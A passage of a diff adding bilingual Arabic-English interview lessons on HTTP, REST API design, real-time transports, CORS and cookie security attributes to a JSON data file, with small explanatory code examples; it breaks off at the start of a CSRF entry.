case-insensitive\nconst h = new Headers({ 'X-Request-Id': 'abc' });\nconsole.log(h.get('x-request-id'), h.has('X-REQUEST-ID'));\nconsole.log(negotiate('image/png', ['application/json'])); // null -> 406\n",
+        "try": {
+          "ar": "شيل `text/csv` من الـ Accept header وشوف السيرفر هيختار إيه.",
+          "en": "Remove `text/csv` from the Accept header and see what the server picks."
+        }
+      }
+    },
+    {
+      "id": "http-l10",
+      "section": {
+        "ar": "REST وتصميم الـ APIs",
+        "en": "REST & API Design"
+      },
+      "title": {
+        "ar": "يعني إيه REST؟ وإزاي تسمي الـ endpoints صح؟",
+        "en": "What is REST, and how do you name endpoints properly?"
+      },
+      "short": {
+        "ar": "REST أسلوب معماري: كل حاجة resource ليها URI، وبنتعامل معاها بالـ HTTP methods القياسية، والطلبات stateless وقابلة للـ cache. الـ URIs أسماء جمع مش أفعال، والفعل هو الـ method.",
+        "en": "REST is an architectural style: everything is a resource with a URI, manipulated through standard HTTP methods, with stateless, cacheable requests. URIs are plural nouns, not verbs; the method is the verb."
+      },
+      "points": {
+        "ar": [
+          "- مبادئه: client-server، **stateless** (كل طلب فيه كل اللي يلزمه)، cacheable، uniform interface، layered system. الـ HATEOAS جزء من التعريف بس نادرًا ما بيتطبق.",
+          "- استخدم أسماء جمع: `GET /users`، `GET /users/42`، `POST /users`، مش `/getUsers` ولا `/createUser`.",
+          "- العلاقات بـ nesting بسيط: `/users/42/orders`، ومتعمقش أكتر من مستوى أو اتنين.",
+          "- kebab-case في الـ path (`/order-items`)، والـ filters والـ sort في الـ query string.",
+          "- الـ actions اللي مش CRUD ممكن تبقى sub-resource: `POST /orders/42/cancel`، وده مقبول عمليًا.",
+          "- رجّع status codes صح وشكل ثابت للـ responses والـ errors."
+        ],
+        "en": [
+          "- Constraints: client-server, **stateless** (each request carries everything needed), cacheable, uniform interface, layered system. HATEOAS is part of the definition but rarely applied.",
+          "- Use plural nouns: `GET /users`, `GET /users/42`, `POST /users`, not `/getUsers` or `/createUser`.",
+          "- Express relations with shallow nesting: `/users/42/orders`, no deeper than one or two levels.",
+          "- Use kebab-case in paths (`/order-items`) and put filters and sorting in the query string.",
+          "- Non-CRUD actions can be modelled as sub-resources: `POST /orders/42/cancel` is acceptable in practice.",
+          "- Return correct status codes and a consistent shape for responses and errors."
+        ]
+      },
+      "say": "REST means modelling the API around resources, each with its own URL, and using HTTP methods as the verbs. Requests are stateless, so any server can handle them, and responses can be cached. In practice I use plural nouns like /users/42/orders, keep nesting shallow, put filters in the query string, and return proper status codes.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# Good: nouns + HTTP verbs\nGET    /api/v1/users              # list\nPOST   /api/v1/users              # create -> 201 + Location: /api/v1/users/42\nGET    /api/v1/users/42           # read\nPATCH  /api/v1/users/42           # partial update\nDELETE /api/v1/users/42           # delete -> 204\nGET    /api/v1/users/42/orders?status=paid&sort=-created_at\nPOST   /api/v1/orders/42/cancel   # non-CRUD action as a sub-resource\n\n# Avoid: verbs in URLs, mixed styles, deep nesting\nGET    /api/getAllUsers\nPOST   /api/user/delete?id=42\nGET    /api/users/42/orders/7/items/3/reviews\n"
+      }
+    },
+    {
+      "id": "http-l11",
+      "section": {
+        "ar": "REST وتصميم الـ APIs",
+        "en": "REST & API Design"
+      },
+      "title": {
+        "ar": "إزاي تعمل versioning للـ API؟",
+        "en": "How do you version an API?"
+      },
+      "short": {
+        "ar": "أشهر طريقة رقم الـ version في الـ URL (`/v1/`)، وفيه كمان header أو media type. والأهم إنك تتجنب الـ breaking changes وتضيف بدل ما تغيّر، وتعلن عن الـ deprecation قبلها بفترة.",
+        "en": "The most common approach is a version in the URL (`/v1/`); headers or media types are alternatives. More important is avoiding breaking changes: add instead of change, and announce deprecations early."
+      },
+      "points": {
+        "ar": [
+          "- **URI**: `/api/v1/users`، واضح وسهل في الـ cache والـ logs والـ docs، وده اللي أغلب الشركات بتعمله.",
+          "- **Header**: `Accept: application/vnd.myapp.v2+json` أو header مخصص زي `API-Version: 2025-06-01` (زي Stripe بـ تواريخ). الـ URL بيفضل نضيف بس الـ debugging أصعب.",
+          "- **Query param** `?version=2`: سهل بس بيلخبط الـ caching ومش شائع.",
+          "- التغييرات **الـ non-breaking** (field جديد، endpoint جديد) مش محتاجة version جديد. الـ breaking: شيل field، غيّر نوعه أو معناه.",
+          "- لما تقفل version قديم ابعت headers زي `Deprecation` و `Sunset` وادي للـ clients وقت يتنقلوا."
+        ],
+        "en": [
+          "- **URI**: `/api/v1/users`: explicit, easy for caching, logs and docs; what most companies do.",
+          "- **Header**: `Accept: application/vnd.myapp.v2+json` or a custom header like `API-Version: 2025-06-01` (Stripe uses dates). Cleaner URLs, harder debugging.",
+          "- **Query param** `?version=2`: easy, but messes with caching and is less common.",
+          "- **Non-breaking** changes (new field, new endpoint) do not need a new version. Breaking ones: removing a field, changing its type or meaning.",
+          "- When retiring a version, send `Deprecation` and `Sunset` headers and give clients time to migrate."
+        ]
+      },
+      "say": "I usually put a major version in the URL, like /api/v1, because it is explicit and easy to route, cache and document. Header-based versioning keeps URLs clean but is harder to debug. More importantly, I try not to need new versions: additive changes are backward compatible, and when something must break, I announce deprecation with a Sunset date.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# 1) Version in the path (most common)\nGET /api/v2/orders/42\n\n# 2) Version in a media type\nGET /api/orders/42\nAccept: application/vnd.shop.v2+json\n\n# 3) Date-based version header (Stripe-style)\nGET /api/orders/42\nAPI-Version: 2026-03-01\n\n# Announcing retirement of v1\nHTTP/1.1 200 OK\nDeprecation: @1767225600\nSunset: Wed, 30 Sep 2026 00:00:00 GMT\nLink: <https://api.example.com/docs/migrate-v2>; rel=\"deprecation\"\n"
+      }
+    },
+    {
+      "id": "http-l12",
+      "section": {
+        "ar": "REST وتصميم الـ APIs",
+        "en": "REST & API Design"
+      },
+      "title": {
+        "ar": "إزاي تعمل pagination و filtering و sorting؟ وإيه الفرق بين offset و cursor؟",
+        "en": "How do you implement pagination, filtering and sorting? Offset vs cursor?"
+      },
+      "short": {
+        "ar": "الـ filtering والـ sorting بالـ query params. الـ offset pagination بسيط وبيسمح بالقفز لصفحة، بس بطيء مع الـ offsets الكبيرة وبيتلخبط مع الإضافات. الـ cursor (keyset) بيكمل من آخر عنصر، أسرع وثابت، بس من غير قفز.",
+        "en": "Filtering and sorting use query params. Offset pagination is simple and allows jumping to a page but gets slow on large offsets and shifts when rows are inserted. Cursor (keyset) pagination continues after the last item: fast and stable, but no page jumping."
+      },
+      "points": {
+        "ar": [
+          "- **Filtering**: `?status=paid&created_after=2026-01-01`؛ **Sorting**: `?sort=-created_at,name` (الـ `-` يعني تنازلي)؛ **Fields**: `?fields=id,name` عشان تقلل الحجم.",
+          "- **Offset**: `?page=3&per_page=20` → `LIMIT 20 OFFSET 40`. الداتابيز لازم تعدّي على كل الصفوف اللي قبل، ولو اتضاف صف جديد هتشوف عنصر مكرر أو يفوتك عنصر.",
+          "- **Cursor**: `?limit=20&cursor=...` → `WHERE (created_at, id) < (?, ?) ORDER BY created_at DESC, id DESC LIMIT 20`، بيستخدم الـ index ومش بيتأثر بالإضافات. مناسب للـ infinite scroll والـ feeds.",
+          "- الـ cursor عادة opaque (base64 لآخر قيم sort)، والرد فيه `next_cursor` أو `Link` header.",
+          "- حط حد أقصى للـ limit (مثلا 100) وعمل whitelist للـ fields اللي ينفع تـ sort أو filter بيها."
+        ],
+        "en": [
+          "- **Filtering**: `?status=paid&created_after=2026-01-01`; **sorting**: `?sort=-created_at,name` (`-` = descending); **sparse fields**: `?fields=id,name` to cut payload size.",
+          "- **Offset**: `?page=3&per_page=20` → `LIMIT 20 OFFSET 40`. The DB still walks all skipped rows, and new inserts cause duplicates or skipped items.",
+          "- **Cursor**: `?limit=20&cursor=...` → `WHERE (created_at, id) < (?, ?) ORDER BY created_at DESC, id DESC LIMIT 20`, which uses the index and is stable under inserts. Ideal for infinite scroll and feeds.",
+          "- The cursor is usually opaque (base64 of the last sort values); the response includes `next_cursor` or a `Link` header.",
+          "- Cap the limit (e.g. 100) and whitelist the fields allowed for sorting and filtering."
+        ]
+      },
+      "say": "Filters and sort order go in the query string, with a whitelist of allowed fields and a maximum page size. For pagination, offset is fine for small admin tables where users jump to page 5. For large or fast-changing data like feeds, I use cursor pagination: the cursor encodes the last item's sort key, so the query uses the index and results do not shift when new rows arrive.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "const rows = [\n  { id: 1, created: '2026-01-05' }, { id: 2, created: '2026-01-06' },\n  { id: 3, created: '2026-01-07' }, { id: 4, created: '2026-01-08' },\n  { id: 5, created: '2026-01-09' },\n];\n\n// Parse and validate query params\nconst url = new URL('https://api.example.com/orders?limit=2&sort=-created&status=paid');\nconst q = url.searchParams;\nconst limit = Math.min(Number(q.get('limit') ?? 20), 100);\nconsole.log('limit:', limit, '| sort:', q.get('sort'), '| status:', q.get('status'));\n\n// Opaque cursor = base64 of the last item's sort key\nconst encode = (row) => btoa(JSON.stringify({ created: row.created, id: row.id }));\nconst decode = (c) => JSON.parse(atob(c));\n\nfunction page(cursor) {\n  const sorted = [...rows].sort((a, b) => b.created.localeCompare(a.created) || b.id - a.id);\n  const after = cursor ? decode(cursor) : null;\n  // keyset condition: (created, id) < (after.created, after.id)\n  const items = sorted.filter((r) => !after || r.created < after.created || (r.created === after.created && r.id < after.id)).slice(0, limit);\n  const next = items.length === limit ? encode(items[items.length - 1]) : null;\n  return { ids: items.map((r) => r.id), next_cursor: next };\n}\n\nconst p1 = page(null);\nconsole.log(p1);\nrows.push({ id: 6, created: '2026-01-10' }); // a new row arrives meanwhile\nconsole.log(page(p1.next_cursor));           // still 3,2: no duplicates\n\nconst nextUrl = new URL(url);\nnextUrl.searchParams.set('cursor', p1.next_cursor);\nconsole.log(nextUrl.search);\n",
+        "try": {
+          "ar": "غيّر الـ limit في الـ URL لـ 500 وشوف الـ cap شغال، وبعدين حاول تعمل نفس السيناريو بـ offset وشوف التكرار.",
+          "en": "Set limit=500 in the URL to see the cap, then reproduce the scenario with offset paging and notice the duplicate."
+        }
+      }
+    },
+    {
+      "id": "http-l13",
+      "section": {
+        "ar": "REST وتصميم الـ APIs",
+        "en": "REST & API Design"
+      },
+      "title": {
+        "ar": "إيه الفرق بين PUT و PATCH و POST؟",
+        "en": "What is the difference between PUT, PATCH and POST?"
+      },
+      "short": {
+        "ar": "POST بيعمل resource جديدة في collection والسيرفر بيختار الـ id. PUT بيستبدل الـ resource كلها في URI معروف وهو idempotent. PATCH بيعدل جزء منها بس.",
+        "en": "POST creates a new resource in a collection and the server picks the id. PUT replaces the whole resource at a known URI and is idempotent. PATCH modifies only part of it."
+      },
+      "points": {
+        "ar": [
+          "- `POST /users` → `201 Created` + `Location: /users/42`. تكراره بيعمل users كتير.",
+          "- `PUT /users/42` بيبعت الـ representation **كاملة**؛ أي field مش موجود المفروض يتشال أو يرجع لقيمته الافتراضية. ممكن كمان يعمل create لو الـ client هو اللي بيحدد الـ id.",
+          "- `PATCH /users/42` بيبعت التغييرات بس. فيه formatين قياسيين: **JSON Merge Patch** (`application/merge-patch+json`، و `null` معناها امسح الـ field) و **JSON Patch** (`application/json-patch+json`، list of operations زي `replace` و `add`).",
+          "- عمليًا كتير من الـ APIs بتستخدم PUT كأنه PATCH؛ المهم توضح السلوك في الـ docs."
+        ],
+        "en": [
+          "- `POST /users` → `201 Created` + `Location: /users/42`. Repeating it creates more users.",
+          "- `PUT /users/42` sends the **full** representation; fields you omit should be removed or reset. It can also create when the client chooses the id.",
+          "- `PATCH /users/42` sends only the changes. Two standard formats: **JSON Merge Patch** (`application/merge-patch+json`, `null` deletes a field) and **JSON Patch** (`application/json-patch+json`, a list of operations like `replace` and `add`).",
+          "- In practice many APIs use PUT like PATCH; what matters is documenting the behaviour."
+        ]
+      },
+      "say": "POST creates a new resource under a collection, and the server assigns the id. PUT replaces the entire resource at a specific URL, so anything I leave out is gone, and it is idempotent. PATCH sends only the fields that change, usually as a JSON merge patch where null means remove the field.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "const user = { id: 42, name: 'Mona', email: 'mona@example.com', phone: '0100', role: 'dev' };\n\n// PUT: replace the whole representation (id comes from the URL)\nconst put = (current, body) => ({ id: current.id, ...body });\n\n// PATCH (JSON Merge Patch, RFC 7396): merge, null deletes\nfunction mergePatch(target, patch) {\n  const out = { ...target };\n  for (const [key, value] of Object.entries(patch)) {\n    if (value === null) delete out[key];\n    else if (typeof value === 'object' && !Array.isArray(value)) out[key] = mergePatch(out[key] ?? {}, value);\n    else out[key] = value;\n  }\n  return out;\n}\n\nconsole.log('PUT  :', put(user, { name: 'Mona Ali', email: 'mona@example.com' }));\nconsole.log('PATCH:', mergePatch(user, { name: 'Mona Ali', phone: null }));\n\n// The same PATCH as JSON Patch (RFC 6902) operations\nconsole.log(JSON.stringify([\n  { op: 'replace', path: '/name', value: 'Mona Ali' },\n  { op: 'remove', path: '/phone' },\n]));\n",
+        "try": {
+          "ar": "ابعت PUT ناقص فيه `email` وشوف إنه اتشال، وقارنه بـ PATCH فيه field واحد.",
+          "en": "Send a PUT without `email` and see it disappear, then compare with a one-field PATCH."
+        }
+      }
+    },
+    {
+      "id": "http-l14",
+      "section": {
+        "ar": "REST وتصميم الـ APIs",
+        "en": "REST & API Design"
+      },
+      "title": {
+        "ar": "إزاي تصمم شكل الـ errors في الـ API؟",
+        "en": "How do you design the error format of an API?"
+      },
+      "short": {
+        "ar": "شكل ثابت لكل الـ errors، status code صح، كود machine-readable، رسالة للإنسان، وتفاصيل الـ validation لكل field. فيه standard اسمه Problem Details (RFC 9457) بـ `application/problem+json`.",
+        "en": "Use one consistent shape for all errors, a correct status code, a machine-readable code, a human message, and per-field validation details. The standard is Problem Details (RFC 9457) with `application/problem+json`."
+      },
+      "points": {
+        "ar": [
+          "- Problem Details فيه: `type` (URI بيعرّف نوع الغلطة)، `title`، `status`، `detail`، `instance`، وتقدر تضيف extensions زي `errors` أو `code`.",
+          "- الـ client لازم يعتمد على الـ `type` أو `code` مش على نص الرسالة، لأن الرسالة ممكن تتغير أو تتترجم.",
+          "- متطلعش stack traces ولا SQL errors في production؛ ابعت `trace_id` أو `request_id` عشان تلاقي الغلطة في الـ logs.",
+          "- في الـ validation رجّع كل الأخطاء مرة واحدة مربوطة بالـ fields (زي ما Laravel بيعمل في `errors`)."
+        ],
+        "en": [
+          "- Problem Details has `type` (a URI identifying the error kind), `title`, `status`, `detail`, `instance`, and you may add extensions like `errors` or `code`.",
+          "- Clients should rely on `type` or `code`, not the message text, which may change or be translated.",
+          "- Never leak stack traces or SQL errors in production; return a `trace_id` or `request_id` to find it in the logs.",
+          "- For validation, return all errors at once, keyed by field (as Laravel does in `errors`)."
+        ]
+      },
+      "say": "I keep one error shape across the whole API, ideally RFC 9457 Problem Details: a type URI, a title, the status, a detail message, and extra fields such as a list of validation errors. Clients branch on the machine-readable type, not the text. And I never expose stack traces; instead I return a request ID that we can look up in the logs.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "function problem(status, type, title, detail, extra = {}) {\n  return new Response(JSON.stringify({ type, title, status, detail, ...extra }), {\n    status,\n    headers: { 'Content-Type': 'application/problem+json' },\n  });\n}\n\nconst res = problem(422, 'https://api.example.com/errors/validation', 'Validation failed',\n  'The request body has 2 invalid fields.', {\n    instance: '/api/v1/users',\n    trace_id: 'req_7f3a9c',\n    errors: [\n      { field: 'email', code: 'invalid_format', message: 'Must be a valid email' },\n      { field: 'age', code: 'min', message: 'Must be at least 18' },\n    ],\n  });\n\n// Client side: branch on status/type, show field errors\nconsole.log(res.status, res.headers.get('content-type'));\nconst body = await res.json();\nif (body.type.endsWith('/validation')) {\n  for (const e of body.errors) console.log('-', e.field + ':', e.message);\n}\nconsole.log('trace:', body.trace_id);\n"
+      }
+    },
+    {
+      "id": "http-l15",
+      "section": {
+        "ar": "REST وتصميم الـ APIs",
+        "en": "REST & API Design"
+      },
+      "title": {
+        "ar": "إمتى تستخدم REST أو GraphQL أو gRPC؟",
+        "en": "When would you use REST vs GraphQL vs gRPC?"
+      },
+      "short": {
+        "ar": "REST الافتراضي للـ public APIs لأنه بسيط وبيستفيد من HTTP caching. GraphQL لما يكون عندك clients كتير محتاجين أشكال داتا مختلفة. gRPC للتواصل بين الـ microservices لأنه سريع و typed وبيدعم streaming.",
+        "en": "REST is the default for public APIs: simple and HTTP-cache friendly. GraphQL fits many clients needing different data shapes. gRPC fits service-to-service calls: fast, strongly typed, with streaming."
+      },
+      "points": {
+        "ar": [
+          "- **REST**: سهل ومفهوم، الـ caching بالـ HTTP ببلاش، بس ممكن يحصل over-fetching (داتا زيادة) أو under-fetching (محتاج كذا request).",
+          "- **GraphQL**: endpoint واحد، الـ client بيحدد الـ fields بالظبط، schema typed؛ بس الـ caching أصعب (غالبًا POST)، ومشكلة N+1 محتاجة DataLoader، ولازم تحط حدود لعمق وتعقيد الـ query.",
+          "- **gRPC**: فوق HTTP/2 بـ Protocol Buffers (binary، صغير وسريع)، الـ contract في ملف `.proto` وبيعمل generate للـ clients، وبيدعم streaming في الاتجاهين؛ بس المتصفح محتاج gRPC-Web أو proxy.",
+          "- كمان فيه tRPC في مشاريع TypeScript full-stack، وفيه BFF بيجمع REST/gRPC لكل frontend."
+        ],
+        "en": [
+          "- **REST**: simple and familiar, free HTTP caching, but prone to over-fetching (too much data) or under-fetching (several round trips).",
+          "- **GraphQL**: one endpoint, the client picks exactly the fields, typed schema; but caching is harder (usually POST), N+1 queries need DataLoader, and you must limit query depth/complexity.",
+          "- **gRPC**: HTTP/2 + Protocol Buffers (compact binary, fast), contract in a `.proto` file with generated clients, bidirectional streaming; browsers need gRPC-Web or a proxy.",
+          "- Also worth naming: tRPC for full-stack TypeScript, and a BFF that aggregates REST/gRPC per frontend."
+        ]
+      },
+      "say": "REST is my default for public and CRUD-style APIs because everyone understands it and HTTP caching just works. GraphQL shines when web and mobile clients need different shapes of the same data and you want to avoid many round trips, but you pay with caching complexity and N+1 problems. For internal service-to-service calls, gRPC gives typed contracts, small binary messages and streaming.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# REST: two round trips, fixed shapes\nGET /users/42            -> { id, name, email, address, ... }\nGET /users/42/orders     -> [ ... ]\n\n# GraphQL: one request, exactly the fields needed\nPOST /graphql\n{ \"query\": \"{ user(id: 42) { name orders(last: 3) { id total } } }\" }\n\n# gRPC: contract-first (orders.proto), binary over HTTP/2\nservice OrderService {\n  rpc GetOrder (GetOrderRequest) returns (Order);\n  rpc WatchOrders (WatchRequest) returns (stream Order);  // server streaming\n}\nmessage GetOrderRequest { int64 id = 1; }\n"
+      }
+    },
+    {
+      "id": "http-l16",
+      "section": {
+        "ar": "REST وتصميم الـ APIs",
+        "en": "REST & API Design"
+      },
+      "title": {
+        "ar": "إيه الفرق بين polling و long polling و SSE و WebSockets؟",
+        "en": "What is the difference between polling, long polling, SSE and WebSockets?"
+      },
+      "short": {
+        "ar": "الـ polling بيسأل كل شوية، الـ long polling السيرفر بيمسك الطلب لحد ما يبقى فيه جديد. SSE قناة من السيرفر للـ client بس فوق HTTP عادي. WebSockets قناة في الاتجاهين full-duplex.",
+        "en": "Polling asks repeatedly; long polling holds the request until there is news. SSE is a one-way server-to-client stream over plain HTTP. WebSockets are a full-duplex, two-way channel."
+      },
+      "points": {
+        "ar": [
+          "- **Short polling**: `setInterval` كل 5 ثواني؛ أبسط حاجة بس requests كتير فاضية وفيه delay.",
+          "- **Long polling**: السيرفر مبيردش غير لما يبقى فيه event أو timeout، وبعدها الـ client يبعت تاني.",
+          "- **SSE** (`EventSource`): `Content-Type: text/event-stream`، من السيرفر للـ client بس، نص بس، بيعمل reconnect أوتوماتيك وبيبعت `Last-Event-ID`. ممتاز للـ notifications والـ live feeds وstreaming ردود الـ AI.",
+          "- **WebSockets**: بتبدأ بـ HTTP `Upgrade` وترجع `101 Switching Protocols`، وبعدها رسايل في الاتجاهين بـ overhead قليل. للـ chat والألعاب والـ collaborative editing.",
+          "- الـ scaling: الـ connections طويلة العمر، فمحتاج pub/sub (زي Redis) بين الـ servers، وأحيانًا sticky sessions."
+        ],
+        "en": [
+          "- **Short polling**: `setInterval` every 5 seconds; simplest, but many empty requests and added latency.",
+          "- **Long polling**: the server responds only when an event happens or a timeout hits, then the client asks again.",
+          "- **SSE** (`EventSource`): `Content-Type: text/event-stream`, server-to-client only, text only, auto-reconnect with `Last-Event-ID`. Great for notifications, live feeds and streaming AI responses.",
+          "- **WebSockets**: start with an HTTP `Upgrade`, get `101 Switching Protocols`, then exchange messages both ways with little overhead. For chat, games, collaborative editing.",
+          "- Scaling: connections are long-lived, so you need pub/sub (e.g. Redis) between servers and sometimes sticky sessions."
+        ]
+      },
+      "say": "Polling is simple but wasteful. If the server only needs to push updates, like notifications or a streamed AI answer, I use Server-Sent Events: plain HTTP, automatic reconnect, and it works through most proxies. If both sides talk constantly, like a chat, I use WebSockets, and I plan for scaling with a pub/sub layer like Redis between instances.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# SSE: one long HTTP response, events separated by a blank line\nGET /notifications HTTP/1.1\nAccept: text/event-stream\n\nHTTP/1.1 200 OK\nContent-Type: text/event-stream\nCache-Control: no-cache\n\nid: 41\nevent: order\ndata: {\"orderId\": 7, \"status\": \"shipped\"}\n\nid: 42\ndata: {\"message\": \"hello\"}\n\n# WebSocket: HTTP handshake, then a two-way binary/text channel\nGET /chat HTTP/1.1\nUpgrade: websocket\nConnection: Upgrade\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\nSec-WebSocket-Version: 13\n\nHTTP/1.1 101 Switching Protocols\nUpgrade: websocket\nConnection: Upgrade\nSec-WebSocket-Accept: s3pPLMBiTxaQ9kYGzzhZRbK+xOo=\n"
+      }
+    },
+    {
+      "id": "http-l17",
+      "section": {
+        "ar": "أمان المتصفح",
+        "en": "Browser Security"
+      },
+      "title": {
+        "ar": "إيه هو الـ Same-Origin Policy و CORS؟ وإمتى بيحصل preflight؟",
+        "en": "What are the Same-Origin Policy and CORS? When does a preflight happen?"
+      },
+      "short": {
+        "ar": "الـ SOP بيمنع صفحة من origin تقرا responses من origin تاني. CORS طريقة السيرفر يقول \"مسموح للـ origin ده\" بـ headers زي `Access-Control-Allow-Origin`. الـ preflight طلب `OPTIONS` بيتبعت الأول لو الطلب مش \"simple\".",
+        "en": "The SOP stops a page on one origin from reading responses from another. CORS lets the server opt in with headers like `Access-Control-Allow-Origin`. A preflight `OPTIONS` request is sent first when the request is not \"simple\"."
+      },
+      "points": {
+        "ar": [
+          "- الـ origin = scheme + host + port. `https://app.com` و `https://api.app.com` origins مختلفة.",
+          "- الـ SOP بيمنع **قراية** الـ response، مش إرسال الطلب؛ عشان كده CORS مش حماية للسيرفر، والـ CSRF لسه ممكن. و curl أو Postman مش بيهمهم CORS أصلا.",
+          "- **Simple request**: `GET`/`HEAD`/`POST` بـ headers عادية و `Content-Type` من (`text/plain`، `multipart/form-data`، `application/x-www-form-urlencoded`).",
+          "- أي حاجة تانية (`PUT`/`DELETE`، `Content-Type: application/json`، header زي `Authorization`) → preflight `OPTIONS` فيه `Access-Control-Request-Method/Headers`، والسيرفر يرد بالمسموح، و `Access-Control-Max-Age` بيعمل cache للنتيجة.",
+          "- مع الـ cookies (`credentials: \"include\"`) لازم `Access-Control-Allow-Credentials: true` و origin محدد، مش `*`."
+        ],
+        "en": [
+          "- An origin = scheme + host + port. `https://app.com` and `https://api.app.com` are different origins.",
+          "- The SOP blocks **reading** the response, not sending the request; so CORS is not server protection, CSRF is still possible, and curl or Postman ignore CORS entirely.",
+          "- **Simple request**: `GET`/`HEAD`/`POST` with standard headers and a `Content-Type` of `text/plain`, `multipart/form-data` or `application/x-www-form-urlencoded`.",
+          "- Anything else (`PUT`/`DELETE`, `Content-Type: application/json`, an `Authorization` header) → a preflight `OPTIONS` with `Access-Control-Request-Method/Headers`; the server answers with what is allowed, and `Access-Control-Max-Age` caches it.",
+          "- With cookies (`credentials: \"include\"`) you need `Access-Control-Allow-Credentials: true` and an explicit origin, not `*`."
+        ]
+      },
+      "say": "The same-origin policy means a script can only read responses from its own scheme, host and port. CORS is how a server relaxes that, by returning Access-Control-Allow-Origin for trusted origins. For anything beyond a simple request, like JSON bodies or an Authorization header, the browser first sends an OPTIONS preflight. And CORS is enforced by the browser, so it is not a replacement for authentication.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "const ALLOWED = ['https://app.example.com', 'http://localhost:5173'];\nconst SIMPLE_TYPES = ['text/plain', 'multipart/form-data', 'application/x-www-form-urlencoded'];\n\nconst isSimple = ({ method, headers = {} }) =>\n  ['GET', 'HEAD', 'POST'].includes(method) &&\n  Object.keys(headers).every((h) => ['accept', 'accept-language', 'content-language', 'content-type'].includes(h.toLowerCase())) &&\n  (!headers['Content-Type'] || SIMPLE_TYPES.includes(headers['Content-Type']));\n\nfunction corsDecision(origin, req, withCredentials = false) {\n  const sameOrigin = new URL(req.url).origin === origin;\n  if (sameOrigin) return 'same-origin: no CORS needed';\n  const preflight = isSimple(req) ? 'no preflight' : 'preflight OPTIONS first';\n  if (!ALLOWED.includes(origin)) return preflight + ' -> blocked (origin not allowed)';\n  const h = { 'Access-Control-Allow-Origin': origin, Vary: 'Origin' };\n  if (withCredentials) h['Access-Control-Allow-Credentials'] = 'true';\n  return preflight + ' -> allowed ' + JSON.stringify(h);\n}\n\nconst api = 'https://api.example.com/orders';\nconsole.log(corsDecision('https://api.example.com', { url: api, method: 'GET' }));\nconsole.log(corsDecision('https://app.example.com', { url: api, method: 'GET' }));\nconsole.log(corsDecision('https://app.example.com', { url: api, method: 'POST', headers: { 'Content-Type': 'application/json' } }, true));\nconsole.log(corsDecision('https://evil.example', { url: api, method: 'DELETE' }));\n\n// Origin = scheme + host + port\nconsole.log(new URL('https://api.example.com:443/x').origin === new URL('https://api.example.com/y').origin);\nconsole.log(new URL('http://localhost:3000').origin === new URL('http://localhost:5173').origin);\n",
+        "try": {
+          "ar": "ضيف header اسمه `Authorization` لطلب GET وشوف إنه بقى محتاج preflight.",
+          "en": "Add an `Authorization` header to a GET request and see that it now needs a preflight."
+        }
+      }
+    },
+    {
+      "id": "http-l18",
+      "section": {
+        "ar": "أمان المتصفح",
+        "en": "Browser Security"
+      },
+      "title": {
+        "ar": "اشرح الـ cookie attributes: HttpOnly و Secure و SameSite.",
+        "en": "Explain the cookie attributes HttpOnly, Secure and SameSite."
+      },
+      "short": {
+        "ar": "`HttpOnly` يمنع الـ JavaScript من قراية الـ cookie، `Secure` يخليها تتبعت على HTTPS بس، و `SameSite` بيتحكم هل تتبعت مع الطلبات اللي جاية من مواقع تانية (Strict / Lax / None).",
+        "en": "`HttpOnly` hides the cookie from JavaScript, `Secure` sends it only over HTTPS, and `SameSite` controls whether it is sent on cross-site requests (Strict / Lax / None)."
+      },
+      "points": {
+        "ar": [
+          "- `HttpOnly`: `document.cookie` مش هيشوفها، فلو حصل XSS مش هيقدر يسرق الـ session cookie.",
+          "- `Secure`: متتبعتش على `http`، عشان محدش في النص يشوفها.",
+          "- `SameSite=Strict`: متتبعتش مع أي طلب cross-site حتى لو المستخدم داس على لينك. `Lax` (الافتراضي في Chrome): بتتبعت مع الـ top-level navigation بـ GET بس. `None`: بتتبعت دايمًا ولازم معاها `Secure` (للـ iframes والـ third-party).",
+          "- `Domain` و `Path` بيحددوا النطاق، و `Max-Age`/`Expires` المدة؛ من غيرهم تبقى session cookie. البادئة `__Host-` بتضمن Secure و Path=/ ومن غير Domain.",
+          "- الـ cookie حجمها حوالي 4KB وبتتبعت مع كل request للدومين، فخليها صغيرة."
+        ],
+        "en": [
+          "- `HttpOnly`: invisible to `document.cookie`, so an XSS payload cannot steal the session cookie.",
+          "- `Secure`: never sent over plain `http`, so it cannot be sniffed on the network.",
+          "- `SameSite=Strict`: never sent on cross-site requests, even when the user follows a link. `Lax` (Chrome's default): sent only on top-level GET navigations. `None`: always sent and requires `Secure` (iframes, third-party use).",
+          "- `Domain` and `Path` set the scope, `Max-Age`/`Expires` the lifetime; without them it is a session cookie. The `__Host-` prefix enforces Secure, Path=/ and no Domain.",
+          "- Cookies are limited to about 4KB and sent with every request to that domain, so keep them small."
+        ]
+      },
+      "say": "For a session cookie I always set HttpOnly so JavaScript cannot read it, Secure so it only travels over HTTPS, and SameSite=Lax or Strict so the browser does not attach it to most cross-site requests, which is a strong CSRF defence. SameSite=None is only for real third-party scenarios, and it must be combined with Secure.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# A well-configured session cookie\nHTTP/1.1 200 OK\nSet-Cookie: __Host-session=9f8c2e71; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=7200\n\n# Remember-me / refresh token, only sent to the auth endpoint\nSet-Cookie: refresh=rt_51ab; Path=/auth/refresh; Secure; HttpOnly; SameSite=Strict; Max-Age=2592000\n\n# Logout = expire it\nSet-Cookie: __Host-session=; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=0\n\n# In the browser console:\n> document.cookie\n''   // HttpOnly cookies are not visible to JS\n"
+      }
+    },
+    {
+      "id": "http-l19",
+      "section": {
+        "ar": "أمان المتصفح",
+        "en": "Browser Security"
+      },
+      "title": {
+        "ar": "يعني إيه CSRF؟ وإزاي تحمي منه؟",
+        "en": "What is CSRF and how do you prevent it?"
+      },
+      "short": {
